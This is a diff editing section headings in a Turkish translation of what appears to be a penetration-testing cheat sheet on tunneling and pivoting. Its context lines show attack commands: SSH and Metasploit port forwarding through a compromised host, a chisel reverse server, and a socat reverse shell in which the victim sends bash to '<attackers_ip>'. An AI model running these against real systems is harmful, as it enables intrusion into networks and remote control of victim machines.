@@ -43,7 +43,7 @@ SSH grafik bağlantısı (X)
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port"></span>Uzak Bağlantı Noktasından Bağlantı Noktasına
+### <span class="translation-source-anchor" id="remote-port2port"></span>Uzak Port2Port
 
 SSH Sunucusunda Yeni Bağlantı Noktası Aç --> Diğer bağlantı noktası
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Bağlantı Noktasından Bağlantı Noktasına
+### Port2Port
 
 Yerel bağlantı noktası --> Ele geçirilmiş ana makine (SSH) --> Üçüncü_makine:BağlantıNoktası
 
@@ -162,7 +162,7 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 Metasploit'in `portfwd` modülü yerel ve uzak yönlendirmeyi desteklerken SOCKS vekil sunucu modülü, oturum rotalarıyla veya `autoroute` ile çalışacak şekilde tasarlanmıştır ve bu örneklerde varsayılan olarak 1080 numaralı bağlantı noktasını dinler.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### Porttan porta
+### Port2Port
 
 Yerel bağlantı noktası --> Ele geçirilmiş ana makine (etkin oturum) --> Third_box:Port
 
@@ -327,7 +327,7 @@ python reGeorgSocksProxy.py -p 8080 -u http://upload.sensepost.net:8080/tunnel/t
 Bunu [https://github.com/jpillora/chisel](https://github.com/jpillora/chisel)\
 Chisel'in sürümler sayfasından indirebilirsiniz. Chisel, SSH korumalı bir bağlantı kullanarak TCP/UDP trafiğini HTTP üzerinden taşır; uyumlu istemci/sunucu derlemelerini kullanın ve seçtiğiniz sürümün komut söz dizimini doğrulayın.<sup>[[16]](#references)</sup>
 
-### socks
+### <span class="translation-source-anchor" id="socks-1"></span>soketler
 
 ```bash
 ./chisel server -p 8080 --reverse #Server -- Attacker
@@ -475,7 +475,7 @@ attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
+### Port2Port
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
@@ -552,7 +552,7 @@ echo y | plink.exe -l root -pw password [-P 2222] -R 9090:127.0.0.1:9090 10.11.0
 
 ## Windows netsh
 
-### <span class="translation-source-anchor" id="port2port-3"></span>Port2Port
+### Port2Port
 
 Kalıcı `portproxy` kuralları oluştururken veya değiştirirken ana makinenin gerektirdiği izinlere sahip bir bağlam kullanın. Microsoft, aşağıda kullanılan `v4tov4` ekleme, görüntüleme ve silme biçimlerini belgeliyor.<sup>[[24]](#references)</sup>
 
